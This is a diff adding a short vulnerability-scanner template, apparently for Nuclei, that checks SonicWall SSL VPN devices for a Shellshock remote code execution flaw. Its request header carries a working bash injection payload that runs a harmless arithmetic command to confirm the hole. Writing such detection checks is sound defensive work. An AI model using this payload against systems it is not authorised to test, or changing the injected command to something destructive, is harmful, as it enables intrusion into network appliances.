@@ -1,0 +1,23 @@
+id: sonicwall-ssl-vpn-rce
+info:
+    name: sonicwall-ssl-vpn-rce
+    author: xlens
+    severity: high
+    reference:
+        - https://darrenmartyn.ie/2021/01/24/visualdoor-sonicwall-ssl-vpn-exploit/
+    tags: xlens-seed,sonicwall-ssl-vpn-rce
+variables:
+    r1: '{{rand_int(40000,44800)}}'
+    r2: '{{rand_int(1140000,1144800)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/cgi-bin/jarrewrite.sh'
+      headers:
+        X-Test: () { :; }; echo ; /bin/bash -c 'expr {{r1}} - {{r2}}'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - status_code == 200 && contains(body, to_string(to_string((to_number(r1) - to_number(r2)))))
